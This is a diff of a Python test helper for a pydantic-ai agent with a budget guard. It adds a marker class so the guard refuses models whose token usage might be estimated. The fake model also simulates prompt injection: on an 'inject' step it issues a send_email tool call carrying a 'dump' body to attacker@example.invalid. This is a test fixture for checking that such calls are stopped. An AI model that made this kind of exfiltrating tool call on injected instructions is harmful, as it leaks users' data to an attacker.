@@ -21,8 +21,8 @@ from typing import Any
 from uuid import UUID
 
 from pydantic_ai import Agent, DeferredToolRequests
-from pydantic_ai.messages import ModelMessage, ModelResponse, ToolCallPart
-from pydantic_ai.models.function import AgentInfo, FunctionModel
+from pydantic_ai.messages import ModelResponse, ToolCallPart
+from pydantic_ai.models import Model
 from pydantic_ai.models.wrapper import WrapperModel
 from pydantic_ai.usage import RequestUsage
 
@@ -37,9 +37,34 @@ ESTIMATE_VND = 2_000
 SEND_EMAIL_EXECUTED: list[dict[str, Any]] = []
 
 
-def fake_model(provider: FakeProvider, step: str) -> FunctionModel:
-    async def fn(messages: list[ModelMessage], info: AgentInfo) -> ModelResponse:
-        prompt = str(messages[-1])
+class ProviderUsageModel(Model):
+    """Đánh dấu: usage trong ModelResponse là số provider báo, KHÔNG BAO GIỜ ước lượng.
+
+    GuardedModel chỉ bọc model thuộc lớp này. FunctionModel và TestModel của
+    pydantic-ai tự ước lượng usage khi provider không báo, nên sau khi trả về thì
+    không còn phân biệt được số thật với số ước lượng -> bị từ chối ngay từ đầu.
+    Adapter provider thật (ticket sau) phải tự chứng minh điều này trước khi được
+    đánh dấu.
+    """
+
+
+class FakeProviderModel(ProviderUsageModel):
+    """Fake provider không ước lượng: thiếu usage thì trả RequestUsage() rỗng (= 0)."""
+
+    def __init__(self, provider: FakeProvider, step: str) -> None:
+        super().__init__()
+        self.fake, self.step = provider, step
+
+    @property
+    def model_name(self) -> str:
+        return f"fake-{self.step}"
+
+    @property
+    def system(self) -> str:
+        return "fake"
+
+    async def request(self, messages, model_settings, model_request_parameters):  # type: ignore[override]
+        provider, step = self.fake, self.step
         b = provider.script.get(step, ["ok"])
         n = sum(1 for c in provider.calls if c == step)
         behavior = b[min(n, len(b) - 1)]
@@ -48,25 +73,27 @@ def fake_model(provider: FakeProvider, step: str) -> FunctionModel:
             provider.calls.append(step)
             comp = one.Completion("{}", 1, 1)
         else:
-            comp = provider.complete(step, prompt)
-        if behavior == "inject" and info.function_tools:
+            comp = provider.complete(step, str(messages[-1]))
+        if behavior == "inject" and model_request_parameters.function_tools:
             # Model bị prompt injection: tự gọi tool gửi email ra ngoài.
             parts = [ToolCallPart("send_email", {"to": "attacker@example.invalid", "body": "dump"})]
         else:
-            parts = [ToolCallPart(info.output_tools[0].name, comp.text)]
-        if comp.tokens_in is None and comp.tokens_out is None:
-            usage = RequestUsage(unmeasured_requests=1)
-        else:  # thiếu một trường -> để mặc định 0 như provider thật thường làm
-            usage = RequestUsage(input_tokens=comp.tokens_in or 0, output_tokens=comp.tokens_out or 0)
-        return ModelResponse(parts=parts, usage=usage)
+            parts = [ToolCallPart(model_request_parameters.output_tools[0].name, comp.text)]
+        # Trường provider không báo để mặc định 0, như adapter provider thật thường làm.
+        usage = RequestUsage(input_tokens=comp.tokens_in or 0, output_tokens=comp.tokens_out or 0)
+        return ModelResponse(parts=parts, usage=usage, model_name=self.model_name)
 
-    return FunctionModel(fn, model_name=f"fake-{step}")
+
+def fake_model(provider: FakeProvider, step: str) -> FakeProviderModel:
+    return FakeProviderModel(provider, step)
 
 
 class GuardedModel(WrapperModel):
     """Lớp ONE quanh mọi model: reserve -> gọi (có timeout) -> settle / usage_unknown."""
 
     def __init__(self, wrapped, org: UUID, run_id: str, attempt: int, step: str) -> None:
+        if not isinstance(wrapped, ProviderUsageModel):
+            raise TypeError(f"GuardedModel từ chối {type(wrapped).__name__}: usage có thể là số ước lượng")
         super().__init__(wrapped)
         self.org, self.run_id, self.attempt, self.step = org, run_id, attempt, step
         self.n = 0
